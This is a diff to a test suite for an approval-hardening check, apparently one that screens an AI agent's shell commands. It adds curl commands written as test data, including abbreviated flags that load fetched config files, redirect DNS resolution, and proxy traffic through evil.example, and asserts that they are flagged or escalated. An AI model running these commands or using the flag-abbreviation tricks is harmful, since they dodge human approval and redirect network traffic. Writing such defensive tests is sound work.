@@ -998,7 +998,24 @@ describe("approval taint hardening", () => {
       "wget --inp=fetched-urls.txt",
       "wget -e input=fetched-urls.txt",
       "wget --execute=input=fetched-urls.txt",
+      "curl --conf ./fetched.conf",
+      "curl --confi=./fetched.conf",
+      "curl --config ./fetched.conf",
+      "curl --var url@./fetched.txt --expand-url '{{url}}'",
+      "curl --reso safe.example:443:203.0.113.9 https://safe.example/",
+      "curl --prepr socks5://evil.example:1080 https://safe.example/",
     ]) {
+      if (urlListCmd.includes("--reso") || urlListCmd.includes("--prepr")) {
+        const verdict = evaluateApprovalTaint({
+          kind: "command",
+          action: commandAction(urlListCmd),
+          item: commandItem(),
+          ownerTexts,
+          deniedFingerprints,
+        });
+        expect(verdict.escalate, urlListCmd).toBe(true);
+        continue;
+      }
       expect(classifyBotApproval(commandFacts(urlListCmd)).kind, urlListCmd).toBe("julio");
       const verdict = evaluateApprovalTaint({
         kind: "command",
